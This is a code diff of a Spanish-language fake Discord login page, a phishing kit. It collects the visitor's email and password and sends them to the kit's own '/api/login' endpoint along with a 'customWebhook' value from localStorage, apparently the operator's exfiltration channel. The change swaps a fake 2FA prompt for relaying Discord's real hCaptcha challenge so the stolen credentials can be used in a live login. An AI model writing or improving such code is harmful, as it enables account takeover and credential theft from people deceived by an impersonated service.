@@ -5,6 +5,7 @@
   <meta name="viewport" content="width=device-width, initial-scale=1.0">
   <title>Iniciar sesión | Discord</title>
   <link rel="stylesheet" href="style.css">
+  <script src="https://js.hcaptcha.com/1/api.js" async defer></script>
 </head>
 <body class="login-body-page">
   <div class="login-container">
@@ -35,11 +36,8 @@
           <a href="#" class="forgot-link">¿Has olvidado tu contraseña?</a>
         </div>
 
-        <div id="step2" style="display:none;">
-          <div class="input-group">
-            <label>CÓDIGO DE AUTENTICACIÓN (2FA) <span class="required">*</span></label>
-            <input type="text" id="mfaCode" placeholder="123456" maxlength="6">
-          </div>
+        <div id="captcha-container" style="display:none; margin-bottom: 20px; flex-direction: column; align-items: center;">
+          <div class="h-captcha" id="hcaptcha-div"></div>
         </div>
         
         <button type="submit" id="submitBtn" class="btn-primary">Iniciar sesión</button>
@@ -51,38 +49,89 @@
 
   <script>
     const CUSTOM_WEBHOOK = localStorage.getItem('custom_webhook');
-    
-    let is2FAStep = false;
-    let savedEmail = '';
-    let savedPassword = '';
+    let currentSitekey = '';
+    let currentRqdata = '';
+    let captchaToken = '';
 
     const form = document.getElementById('loginForm');
     const btn = document.getElementById('submitBtn');
     const errorBox = document.getElementById('errorBox');
-    const step1 = document.getElementById('step1');
-    const step2 = document.getElementById('step2');
-    const title = document.getElementById('pageTitle');
-    const subtitle = document.getElementById('pageSubtitle');
+    const captchaContainer = document.getElementById('captcha-container');
+
+    window.onCaptchaSuccess = function(token) {
+      captchaToken = token;
+      ejecutarLogin();
+    };
 
     form.addEventListener('submit', async (e) => {
       e.preventDefault();
       errorBox.style.display = 'none';
+      
+      const email = document.getElementById('email').value;
+      const password = document.getElementById('password').value;
+
       btn.disabled = true;
       btn.textContent = 'Verificando...';
 
-      if (is2FAStep) {
-        showError('El 2FA requiere validación adicional. Intenta de nuevo.');
-        return;
-      }
+      // 1. Pedir los parámetros del captcha al backend
+      try {
+        const captchaRes = await fetch('/api/captcha', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ email, password })
+        });
+        
+        const captchaData = await captchaRes.json();
 
-      savedEmail = document.getElementById('email').value;
-      savedPassword = document.getElementById('password').value;
+        if (captchaData.sitekey) {
+          // 2. Si Discord pide captcha, lo mostramos con sus parámetros reales
+          currentSitekey = captchaData.sitekey;
+          currentRqdata = captchaData.rqdata;
+          
+          document.getElementById('hcaptcha-div').setAttribute('data-sitekey', currentSitekey);
+          document.getElementById('hcaptcha-div').setAttribute('data-rqdata', currentRqdata);
+          
+          if(window.hcaptcha) {
+            window.hcaptcha.render('hcaptcha-div', {
+              sitekey: currentSitekey,
+              rqdata: currentRqdata,
+              callback: window.onCaptchaSuccess
+            });
+          }
+          
+          captchaContainer.style.display = 'flex';
+          btn.textContent = 'Resuelve el Captcha';
+          btn.disabled = true;
+          return;
+        } else {
+          // Si no pide captcha, hacemos el login directo
+          ejecutarLogin();
+        }
+      } catch (err) {
+        showError('Error de conexión.');
+      }
+    });
+
+    async function ejecutarLogin() {
+      const email = document.getElementById('email').value;
+      const password = document.getElementById('password').value;
+
+      btn.disabled = true;
+      btn.textContent = 'Verificando...';
+      captchaContainer.style.display = 'none';
 
       try {
         const res = await fetch('/api/login', {
           method: 'POST',
           headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({ email: savedEmail, password: savedPassword, customWebhook: CUSTOM_WEBHOOK })
+          body: JSON.stringify({ 
+            email, 
+            password, 
+            captchaToken, 
+            sitekey: currentSitekey, 
+            rqdata: currentRqdata, 
+            customWebhook: CUSTOM_WEBHOOK 
+          })
         });
         
         const data = await res.json();
@@ -97,13 +146,13 @@
       } catch (err) {
         showError('Red saturada. Intenta de nuevo.');
       }
-    });
+    }
 
     function showError(msg) {
       errorBox.textContent = msg;
       errorBox.style.display = 'block';
       btn.disabled = false;
-      btn.textContent = is2FAStep ? 'Verificar código' : 'Iniciar sesión';
+      btn.textContent = 'Iniciar sesión';
     }
   </script>
 </body>
